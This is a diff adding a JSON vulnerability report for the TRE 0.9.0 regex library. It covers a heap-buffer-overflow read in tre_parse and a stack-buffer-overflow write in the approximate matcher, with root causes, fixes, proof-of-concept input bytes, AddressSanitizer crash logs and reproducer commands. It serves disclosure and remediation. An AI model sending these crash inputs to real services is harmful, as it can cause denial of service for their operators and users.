@@ -1,3 +1,59 @@
 {
- "vulnerabilities": []
+ "schema_version": 2,
+ "project": "TRE 0.9.0 (laurikari/tre)",
+ "vulnerabilities": [
+  {
+   "id": "vuln-1",
+   "title_en": "Heap-buffer-overflow read in tre_parse() at lib/tre-parse.c:1224 on a length-delimited pattern",
+   "severity": "high",
+   "type": "heap-buffer-overflow",
+   "sanitizer": "AddressSanitizer",
+   "location": "lib/tre-parse.c:1224 in tre_parse (reached from lib/tre-compile.c:1890 in tre_compile and lib/regcomp.c:121 in tre_regncompb)",
+   "cwe": "CWE-125",
+   "root_cause_en": "tre_parse() and its helpers operate on a length-delimited pattern (ctx->re_end), but several lookahead paths dereference bytes before checking the bound. The reported 6-byte input (01 01 00 00 10 28; length-delimited pattern bytes \\0\\0\\0() reaches the unguarded lookahead in tre_parse() at lib/tre-parse.c:1224 and triggers an AddressSanitizer heap-buffer-overflow READ of size 4. Related unguarded sites include the *(ptr + 1) / *(ptr + 2) probes in tre_parse_bracket_items(), the \\) and (?...) checks in tre_parse(), the \\x{...} scan, tre_parse_bound() (where tre_parse_int() can leave r at re_end before switch (*r) and while (*r == L' ')), and parse_literal in REG_LITERAL mode.",
+   "impact_en": "A crafted length-delimited pattern causes an out-of-bounds read in the parser; on ASan-instrumented builds this aborts the process (denial of service). The bounds-check fix makes the 6-byte input exit 0.",
+   "remediation_en": "Check the bound before dereferencing every lookahead. Where the lookahead is a two- or three-byte probe, test ptr + n < re_end first; where the cursor may already be at the end (tre_parse_bound(), parse_literal in REG_LITERAL mode), return the existing error or take the empty-atom path instead of reading.",
+   "exploitation_en": "Attack surface: any caller that compiles a length-delimited pattern with tre_regncompb() or tre_regcomp() on untrusted input. The 6-byte input in trigger_paths reproduces the out-of-bounds read; in the observed ASan build the impact is a sanitizer abort / denial of service rather than a write primitive.",
+   "trigger_paths": [
+    {
+     "path_name_en": "Reported 6-byte input (pattern bytes \\0\\0\\0(): 01 01 00 00 10 28",
+     "poc_hex": "01 01 00 00 10 28",
+     "poc_file": "poc153.bin",
+     "terminal_output": "=================================================================\n==368237==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x602000000040 at pc 0x5632e4cc8226 bp 0x7ffe91ba8250 sp 0x7ffe91ba8248\nREAD of size 4 at 0x602000000040 thread T0\n    #0 0x5632e4cc8225 in tre_parse /src/tre/lib/tre-parse.c:1224:8\n    #1 0x5632e4c9e534 in tre_compile /src/tre/lib/tre-compile.c:1890:13\n    #2 0x5632e4c9ab13 in tre_regncompb /src/tre/lib/regcomp.c:121:9\n    #3 0x5632e4c9a142 in LLVMFuzzerTestOneInput /src/tre/tre_harness.c:26:14\n    #4 0x5632e4c9a4ce in main /src/tre/tre_main.c:13:5\n    #5 0x7ff18ce71d8f in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16\n    #6 0x7ff18ce71e3f in __libc_start_main csu/../csu/libc-start.c:392:3\n    #7 0x5632e4bdc424 in _start (/src/tre/repro+0x36424) (BuildId: f758d8e781f59599915f480a3151783cf1b12570)\n\n0x602000000040 is located 0 bytes to the right of 16-byte region [0x602000000030,0x602000000040)\nallocated by thread T0 here:\n    #0 0x5632e4c5f26e in __interceptor_malloc (/src/tre/repro+0xb926e) (BuildId: f758d8e781f59599915f480a3151783cf1b12570)\n    #1 0x5632e4c9aa26 in tre_regncompb /src/tre/lib/regcomp.c:114:12\n    #2 0x5632e4c9a4ce in main /src/tre/tre_main.c:13:5\n    #3 0x7ff18ce71d8f in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16\n\nSUMMARY: AddressSanitizer: heap-buffer-overflow /src/tre/lib/tre-parse.c:1224:8 in tre_parse\nShadow bytes around the buggy address:\n  0x0c047fff7fb0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x0c047fff7fc0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x0c047fff7fd0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x0c047fff7fe0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x0c047fff7ff0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n=>0x0c047fff8000: fa fa 06 fa fa fa 00 00[fa]fa 00 00 fa fa fa fa\n  0x0c047fff8010: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\n  0x0c047fff8020: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\n  0x0c047fff8030: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\n  0x0c047fff8040: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\n  0x0c047fff8050: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\nShadow byte legend (one shadow byte represents 8 application bytes):\n  Addressable:           00\n  Partially addressable: 01 02 03 04 05 06 07 \n  Heap left redzone:       fa\n  Freed heap region:       fd\n  Stack left redzone:      f1\n  Stack mid redzone:       f2\n  Stack right redzone:     f3\n  Stack after return:      f5\n  Stack use after scope:   f8\n  Global redzone:          f9\n  Global init order:       f6\n  Poisoned by user:        f7\n  Container overflow:      fc\n  Array cookie:            ac\n  Intra object redzone:    bb\n  ASan internal:           fe\n  Left alloca redzone:     ca\n  Right alloca redzone:    cb\n==368237==ABORTING",
+     "exit_code": "non-zero (sanitizer abort)"
+    }
+   ],
+   "reproducer_command": "printf '%s' '010100001028' | xxd -r -p > poc.bin\n./repro poc.bin"
+  },
+  {
+   "id": "vuln-2",
+   "title_en": "Stack-buffer-overflow write in tre_tnfa_run_approx() from the fixed 512-entry delete-handling deque",
+   "severity": "high",
+   "type": "stack-buffer-overflow",
+   "sanitizer": "AddressSanitizer",
+   "location": "lib/tre-match-approx.c:488 in tre_tnfa_run_approx (600-way alternation); lib/tre-match-approx.c:622 assertion on the 40-byte input",
+   "cwe": "CWE-121",
+   "root_cause_en": "tre_tnfa_run_approx() keeps the deque of states still to process in a fixed 512-pointer stack array (tre_tnfa_approx_reach_t *ringbuffer[512]). The initial fill enqueues every state reached at the current position without checking the bound, so a TNFA with more than 512 states at one position writes past the array; the propagation loop wraps the ring but only asserts that it is not full, so with NDEBUG a full ring overwrites live entries. A 600-way a|a|...|a alternation (1201-byte input) triggers an ASan stack-buffer-overflow WRITE of size 8 at lib/tre-match-approx.c:488; the original 40-byte input from the report instead trips assert(deque_end != deque_start) at lib/tre-match-approx.c:622 through the same fixed-deque design.",
+   "impact_en": "A crafted regular-expression pattern can overflow the fixed 512-entry stack buffer in the approximate matcher (stack-buffer-overflow write) and abort the process; the 40-byte trigger hits a reachable assertion in the same deque. The fix moves the deque to the heap and doubles it, so both triggers exit 0.",
+   "remediation_en": "Count the live deque entries and move the deque to the heap, doubling its size, when it would otherwise fill. Keep the stack array for small queues; linearise the ring on growth to preserve queue order, and free the heap ring at the end of the block and on allocation failure.",
+   "exploitation_en": "Attack surface: applications that run approximate regular-expression matching (tre_reganexec / tre_regexec with approximate parameters) on untrusted patterns or subjects. The 1201-byte alternation triggers the stack-buffer-overflow write and the 40-byte input triggers the assertion; in sanitizer/assert-enabled builds this is a deterministic crash / denial of service.",
+   "trigger_paths": [
+    {
+     "path_name_en": "Primary trigger: 600-way alternation (1201 bytes) with more than 512 states reached at one position",
+     "poc_hex": "# first 64 bytes (xxd)\n00000000: 0101 617c 617c 617c 617c 617c 617c 617c  ..a|a|a|a|a|a|a|\n00000010: 617c 617c 617c 617c 617c 617c 617c 617c  a|a|a|a|a|a|a|a|\n00000020: 617c 617c 617c 617c 617c 617c 617c 617c  a|a|a|a|a|a|a|a|\n00000030: 617c 617c 617c 617c 617c 617c 617c 617c  a|a|a|a|a|a|a|a|",
+     "poc_file": "poc154b.bin",
+     "terminal_output": "=================================================================\n==369007==ERROR: AddressSanitizer: stack-buffer-overflow on address 0x7ffef1c0a460 at pc 0x5557a701013e bp 0x7ffef1c09370 sp 0x7ffef1c09368\nWRITE of size 8 at 0x7ffef1c0a460 thread T0\n    #0 0x5557a701013d in tre_tnfa_run_approx /src/tre/lib/tre-match-approx.c:488:17\n    #1 0x5557a6ff6b02 in tre_match_approx /src/tre/lib/regexec.c:314:12\n    #2 0x5557a6ff67dc in tre_reganexec /src/tre/lib/regexec.c:332:10\n    #3 0x5557a6ff41ea in LLVMFuzzerTestOneInput /src/tre/tre_harness.c:45:9\n    #4 0x5557a6ff44ce in main /src/tre/tre_main.c:13:5\n    #5 0x7f2d01933d8f in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16\n    #6 0x7f2d01933e3f in __libc_start_main csu/../csu/libc-start.c:392:3\n    #7 0x5557a6f36424 in _start (/src/tre/repro+0x36424) (BuildId: 2322b3b0af3c9615579965d456957347cb7ea57d)\n\nAddress 0x7ffef1c0a460 is located in stack of thread T0 at offset 4320 in frame\n    #0 0x5557a7008f5f in tre_tnfa_run_approx /src/tre/lib/tre-match-approx.c:204\n\n  This frame has 6 object(s):\n    [32, 64) 'default_params.byval'\n    [96, 100) 'next_c' (line 206)\n    [112, 116) 'pos_add_next' (line 209)\n    [128, 136) 'mbstate' (line 213)\n    [160, 180) 'match_costs' (line 234)\n    [224, 4320) 'ringbuffer' (line 478) <== Memory access at offset 4320 overflows this variable\nHINT: this may be a false positive if your program uses some custom stack unwind mechanism, swapcontext or vfork\n      (longjmp and C++ exceptions *are* supported)\nSUMMARY: AddressSanitizer: stack-buffer-overflow /src/tre/lib/tre-match-approx.c:488:17 in tre_tnfa_run_approx\nShadow bytes around the buggy address:\n  0x10005e379430: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x10005e379440: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x10005e379450: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x10005e379460: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x10005e379470: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n=>0x10005e379480: 00 00 00 00 00 00 00 00 00 00 00 00[f3]f3 f3 f3\n  0x10005e379490: f3 f3 f3 f3 f3 f3 f3 f3 f3 f3 f3 f3 00 00 00 00\n  0x10005e3794a0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x10005e3794b0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x10005e3794c0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x10005e3794d0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\nShadow byte legend (one shadow byte represents 8 application bytes):\n  Addressable:           00\n  Partially addressable: 01 02 03 04 05 06 07 \n  Heap left redzone:       fa\n  Freed heap region:       fd\n  Stack left redzone:      f1\n  Stack mid redzone:       f2\n  Stack right redzone:     f3\n  Stack after return:      f5\n  Stack use after scope:   f8\n  Global redzone:          f9\n  Global init order:       f6\n  Poisoned by user:        f7\n  Container overflow:      fc\n  Array cookie:            ac\n  Intra object redzone:    bb\n  ASan internal:           fe\n  Left alloca redzone:     ca\n  Right alloca redzone:    cb\n==369007==ABORTING",
+     "exit_code": "non-zero (sanitizer abort)"
+    },
+    {
+     "path_name_en": "Secondary trigger: 40-byte input from the report reaches assert(deque_end != deque_start) at tre-match-approx.c:622",
+     "poc_hex": "# first 40 bytes (xxd)\n00000000: 0101 0064 645c 773f 3f3f 3f3f 3f3f 3f3f  ...dd\\w?????????\n00000010: 3f3f 3f7b 3231 357d 3e3f 3f40 5c42 5c3c  ???{215}>??@\\B\\<\n00000020: 5c77 5c42 5c3e 5f7e                      \\w\\B\\>_~",
+     "poc_file": "poc154.bin",
+     "terminal_output": "repro: lib/tre-match-approx.c:622: reg_errcode_t tre_tnfa_run_approx(const tre_tnfa_t *, const void *, ssize_t, tre_str_type_t, int *, regamatch_t *, regaparams_t, int, int *): Assertion `deque_end != deque_start' failed.",
+     "exit_code": "non-zero (SIGABRT assertion)"
+    }
+   ],
+   "reproducer_command": "./repro poc154b.bin\n./repro poc154.bin"
+  }
+ ]
 }
